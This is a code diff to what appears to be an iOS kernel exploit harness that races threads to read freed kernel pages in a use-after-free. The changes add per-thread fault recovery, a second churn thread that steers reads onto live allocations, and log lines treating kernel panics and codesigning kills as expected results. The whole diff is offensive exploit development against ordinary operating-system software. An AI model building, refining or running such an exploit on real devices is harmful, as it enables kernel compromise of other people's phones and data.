@@ -58,15 +58,17 @@
 #import <unistd.h>
 extern char **environ;
 
-#define P194_BUILD   @"p194-zombiehunt-v3-settlefilter"
+#define P194_BUILD   @"p194-zombiehunt-v4-tenantbias"
 #define P194_ATTEMPTS 3
 #define P194_SECONDS  10
 #define P194_RACERS    4
 #define P194_ROUNDS   8
 #define P194_SOCKETS  2048
 
-static sigjmp_buf p194_jmp;
-static volatile int p194_in = 0;
+/* v4: per-thread guards — the v2/v3 single static jmp_buf was fine with one
+   racer but is UB with 4 (a fault in one thread longjmps another's context). */
+static __thread sigjmp_buf p194_jmp;
+static __thread volatile int p194_in = 0;
 static void p194_fault(int sig) {
     if (p194_in) { p194_in = 0; siglongjmp(p194_jmp, sig); }
     signal(sig, SIG_DFL); raise(sig);
@@ -280,8 +282,10 @@ static pid_t p194_spawn_guest(void) {
     L(@"ZOMBIE HUNT v2 (threaded — v1 proved the window needs true concurrency): "
       @"capture a divergent fetch under race, confirm with a marker write a fresh "
       @"lookup cannot see, then read the freed pages while kernel allocations churn.");
-    L(@"[!] PANIC-POSSIBLE (the marker write can corrupt a future allocation). "
-      @"One tap per force-quit. Panic = receipt (.ips FIRST).");
+    L(@"[!] TWO DEATH CLASSES NOW KNOWN: kernel panic (receipt, .ips first) and the "
+      @"UNCATCHABLE CODESIGNING kill when a racer reads a decommitted freed page "
+      @"(12:49:06 receipt — expected on this lane; pull the .ips, force-quit, re-roll). "
+      @"One tap per force-quit.");
 
     NSString *armPath = [docs stringByAppendingPathComponent:@"p194_noarm.txt"];
     if ([[NSFileManager defaultManager] fileExistsAtPath:armPath]) {
@@ -325,14 +329,19 @@ static pid_t p194_spawn_guest(void) {
         atomic_store(&sh->stop, false);
         L([NSString stringWithFormat:@"--- S1 attempt %d/%d: threaded race, %d s ---",
            att + 1, P194_ATTEMPTS, P194_SECONDS]);
-        pthread_t t1[P194_RACERS], t2;
+        pthread_t t1[P194_RACERS], t2, t3;
         for (int i = 0; i < P194_RACERS; i++) pthread_create(&t1[i], NULL, p194_r1, sh);
         pthread_create(&t2, NULL, p194_r2, sh);
+        /* v4 tenant-bias: a second churn thread narrows the decommitted-page
+           gap (the 12:49:06 receipt: the racer read a page the kernel had
+           taken back but no tenant had re-taken yet — dense create/free
+           turnover biases reads onto LIVE tenant pages instead). */
+        pthread_create(&t3, NULL, p194_r2, sh);
         time_t deadline = time(NULL) + P194_SECONDS;
         while (time(NULL) < deadline && !atomic_load(&sh->stop)) usleep(20000);
         atomic_store(&sh->stop, true);
         for (int i = 0; i < P194_RACERS; i++) pthread_join(t1[i], NULL);
-        pthread_join(t2, NULL);
+        pthread_join(t2, NULL); pthread_join(t3, NULL);
         L([NSString stringWithFormat:@"  racer: lookups=%llu nulls=%llu intact=%llu captured=%s",
            (unsigned long long)atomic_load(&sh->lookups),
            (unsigned long long)atomic_load(&sh->nulls),
